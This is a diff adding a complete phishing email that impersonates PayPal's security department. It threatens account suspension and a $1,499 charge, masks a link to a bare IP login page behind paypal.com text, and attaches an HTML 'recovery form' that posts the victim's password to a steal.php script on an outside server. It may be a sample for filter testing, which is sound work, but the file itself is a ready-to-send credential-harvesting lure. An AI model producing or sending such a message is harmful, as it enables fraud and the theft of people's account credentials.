@@ -1,0 +1,40 @@
+Return-Path: <bounce-99182@free-mailer-promo.xyz>
+Received: from unknown (HELO mail.free-mailer-promo.xyz) (185.234.219.44)
+        by mx.victim-corp.vn with SMTP; Mon, 11 May 2026 02:11:30 +0700
+Authentication-Results: mx.victim-corp.vn;
+       spf=fail (sender IP 185.234.219.44 is not authorized by paypal.com) smtp.mailfrom=bounce-99182@free-mailer-promo.xyz;
+       dkim=fail (signature verification failed) header.d=paypal-security-check.top;
+       dmarc=fail action=quarantine header.from=paypal-security-check.top
+Date: Mon, 11 May 2026 02:11:25 +0700
+From: "PayPal Security Department <service@paypal.com>" <alert@paypal-security-check.top>
+Reply-To: support.verify.team2026@gmail.com
+To: accounting@victim-corp.vn
+Subject: URGENT!! YOUR PAYPAL ACCOUNT HAS BEEN SUSPENDED - VERIFY IMMEDIATELY!
+Message-ID: <998172635@paypal-security-check.top>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="===============BOUNDARY_PHISH_002=="
+
+--===============BOUNDARY_PHISH_002==
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: 8bit
+
+<html>
+<body>
+<h3>IMMEDIATE ACTION REQUIRED: UNAUTHORIZED TRANSACTION OF $1,499.00 USD</h3>
+<p>Dear Valued Customer,</p>
+<p>We detected an unauthorized login attempt on your PayPal Business account. Your account access has been <b>TEMPORARILY SUSPENDED</b>.</p>
+<p>If you do not verify your password and credit card details within <b>24 HOURS</b>, your account will be permanently closed and $1,499.00 USD will be charged!</p>
+<p>Click here immediately to restore your account:
+<a href="http://185.234.219.44/login-paypal-verify/auth.php?session=99812">https://www.paypal.com/security/resolve</a>
+or use backup link: https://bit.ly/3xPayPalVerifyNow</p>
+<p>You may also open the attached verification form <b>PayPal_Account_Recovery.html</b> to confirm your identity.</p>
+</body>
+</html>
+
+--===============BOUNDARY_PHISH_002==
+Content-Type: text/html; name="PayPal_Account_Recovery.html"
+Content-Disposition: attachment; filename="PayPal_Account_Recovery.html"
+Content-Transfer-Encoding: 8bit
+
+<html><body><form action="http://185.234.219.44/steal.php" method="POST"><input type="password" name="pwd"/></form></body></html>
+--===============BOUNDARY_PHISH_002==--
